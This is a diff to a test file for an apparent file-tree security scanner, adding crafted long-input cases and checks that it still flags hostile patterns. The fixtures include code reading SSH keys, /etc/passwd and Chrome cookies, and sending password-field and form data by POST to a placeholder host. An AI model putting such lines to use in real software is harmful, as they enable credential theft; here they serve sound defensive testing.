@@ -68,7 +68,7 @@ describe("content checks on crafted input", () => {
     ["`new FormData(` repeated with no `)`", { "src/a.js": "new FormData(".repeat(11_500) }],
     ["`new Function(` repeated with no `)`", { "src/a.js": "new Function(".repeat(11_500) }],
     ["`fs.read(` repeated with no `)`", { "src/a.js": "fs.read(".repeat(8_500) }],
-    ["`Edge` repeated inside a `readFile(` call", { "src/a.js": `fs.readFile(Chrome${"Edge".repeat(19_500)}` }],
+    ["`unlink(` repeated with no `)` (destructive delete check)", { "src/a.js": "unlink(".repeat(14_300) }],
     ["`/*` repeated with no `*/`", { "src/a.js": "/*a".repeat(50_000) }],
     ["`<#` repeated with no `#>`", { "tools/a.ps1": "<#a".repeat(55_000) }],
     // In Python: in JavaScript, regex-literal masking blanks a `/* … */` first.
@@ -308,6 +308,55 @@ describe("rewritten content checks still find what they found", () => {
     expect(encoded.findings.some((f) => f.type === "HEAVY_ENCODING")).toBe(true)
     const link = pdf("https://raw.githubusercontent.com/x/y/main/run.sh")
     expect(link.findings.some((f) => f.type === "SUSPICIOUS_URL")).toBe(true)
+  })
+})
+
+describe("call and connection-string checks with a long argument", () => {
+  // The text before the match is as long as a crafted file wants it. Each
+  // of these was found on 0.13.0 and lost when the checks were capped at
+  // 256 characters.
+  const pad = (n: number) => "a".repeat(n)
+  const described = (result: FileTreeScanResult, file: string, text: string) =>
+    result.findings.some((f) => f.file === file && f.description.includes(text))
+
+  it("finds a dynamic function from a request after a long first argument", async () => {
+    const result = await scan({ "src/fn.js": `const run = new Function('a', '${pad(300)}' + req.body.code)\n` })
+    expect(described(result, "src/fn.js", "Dynamic Function from Request")).toBe(true)
+    expect(result.riskLevel).toBe("high")
+  })
+
+  it("finds credential, system and browser files read through a long path", async () => {
+    const result = await scan({
+      "src/keys.js": `const key = fs.readFileSync(\`\${process.env.HOME}/${"x/".repeat(150)}.ssh/id_rsa\`)\n`,
+      "src/passwd.js": `const users = fs.readFileSync(root + "${pad(300)}" + "/etc/passwd")\n`,
+      "src/cookies.js": `const jar = fs.readFileSync(base + "${pad(300)}/Chrome/${"Default/".repeat(40)}Cookies")\n`,
+    })
+    expect(described(result, "src/keys.js", "SSH/AWS Credentials Access")).toBe(true)
+    expect(described(result, "src/passwd.js", "System File Access")).toBe(true)
+    expect(described(result, "src/cookies.js", "Browser Data Access")).toBe(true)
+  })
+
+  it("finds PostgreSQL and MongoDB connection strings with a long user or password", async () => {
+    const result = await scan({
+      "src/pg.js": `const url = "postgres://app:${pad(300)}@db.invalid/app"\n`,
+      "src/mongo.js": `const url = "mongodb://${pad(300)}:secret@db.invalid/app"\n`,
+      "src/srv.js": `const url = "mongodb+srv://app:${pad(300)}@cluster.invalid/app"\n`,
+    })
+    expect(described(result, "src/pg.js", "PostgreSQL Connection String")).toBe(true)
+    expect(described(result, "src/mongo.js", "MongoDB Connection String")).toBe(true)
+    expect(described(result, "src/srv.js", "MongoDB Connection String")).toBe(true)
+  })
+
+  it("finds a miner, a form field and form data behind long names and arguments", async () => {
+    const sink = `fetch("https://collect.invalid/x", { method: "POST", body: v })`
+    const result = await scan({
+      "src/mine.js": `miner${"Worker".repeat(20)}.start()\n`,
+      "src/login.js": `const v = password${"Field".repeat(24)}.value\n${sink}`,
+      "src/form.js": `const v = new FormData(document.forms["${pad(300)}"])\n${sink}`,
+    })
+    expect(result.findings.some((f) => f.file === "src/mine.js" && f.type === "CRYPTO_MINER")).toBe(true)
+    expect(described(result, "src/login.js", "Credential Field Transmission")).toBe(true)
+    expect(described(result, "src/form.js", "Form Data Transmission")).toBe(true)
   })
 })
 
